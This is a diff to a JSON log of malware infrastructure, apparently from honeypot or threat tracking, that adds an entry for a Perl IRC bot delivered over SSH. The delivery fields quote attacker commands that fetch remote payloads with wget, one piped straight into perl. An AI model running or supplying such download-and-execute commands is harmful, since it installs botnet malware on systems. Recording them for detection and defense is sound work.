@@ -264,5 +264,16 @@
     "family": "std000",
     "delivery": "Telnet -> wget http://77.239.124.124:8085/pkgd.armv7l (C2 ordercatgo.duckdns.org)",
     "status": "resolved_not_probed"
+  },
+  {
+    "ip": "210.143.111.146",
+    "port": 3303,
+    "first_seen": "2026-12-08T15:53:34Z",
+    "source_ip": "152.42.220.164",
+    "context": "ssh_perl_irc_bot",
+    "binary_sha256": "707773343261488cb5b754d9831bb24f183cbc11753a7cadac520ea41577ffb5",
+    "family": "perlbot_irc",
+    "delivery": "SSH exec -> wget -qO - http://139.59.105.251/wei | perl",
+    "status": "not_probed"
   }
 ]
